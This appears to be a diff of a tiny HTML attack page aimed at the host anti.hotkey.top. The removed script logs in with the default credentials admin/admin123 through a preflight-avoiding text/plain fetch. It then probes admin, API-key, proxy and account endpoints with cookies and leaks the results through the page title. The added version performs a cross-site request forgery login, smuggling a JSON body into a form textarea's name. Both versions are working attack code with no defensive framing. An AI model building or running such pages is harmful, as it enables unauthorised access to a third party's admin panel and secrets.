@@ -1,16 +1,12 @@
-<!doctype html><meta charset=utf-8><title>p</title><script>
-const B='https://anti.hotkey.top';var o=[];
-function L(s){o.push(s);document.title=o.join('|').slice(0,250);}
-(async()=>{
-try{
-let r=await fetch(B+'/api/auth/login',{method:'POST',headers:{'Content-Type':'text/plain;charset=UTF-8'},body:JSON.stringify({username:'admin',password:'admin123'}),credentials:'include'});
-L('login '+r.status);
-}catch(e){L('lerr '+e)}
-await new Promise(z=>setTimeout(z,700));
-let ps=['/api/auth/me','/api/keys','/api/hub/endpoints','/api/overview','/api/settings','/api/templates','/api/portal/accounts','/api/portal/proxies','/api/portal/subaccounts','/api/admin/api-token','/api/admin/suppliers','/api/vms','/api/vms/sessions','/api/usage/accounts','/api/dashboard/live','/api/admin/runtime-health'];
-for(const p of ps){
- try{let x=await fetch(B+p,{credentials:'include'});L(p+' '+x.status);}catch(e){L(p+' e');}
-}
-try{window.open(B+'/api/keys','_blank');window.open(B+'/api/hub/endpoints','_blank');}catch(e){}
-})();
+<!doctype html><meta charset=utf-8><title>q2</title>
+<body>
+<iframe name="f" id="f" style="width:600px;height:200px"></iframe>
+<form id="lf" method="POST" target="f" action="https://anti.hotkey.top/api/auth/login" accept-charset="utf-8">
+<textarea name='{"username":"admin","password":"admin123","x":"'>"}</textarea>
+</form>
+<script>
+ld=function(){document.title='loaded '+Date.now()};
+f.addEventListener('load',ld);
+lf.submit();
+setTimeout(()=>{document.title='done '+Date.now();},4000);
 </script>
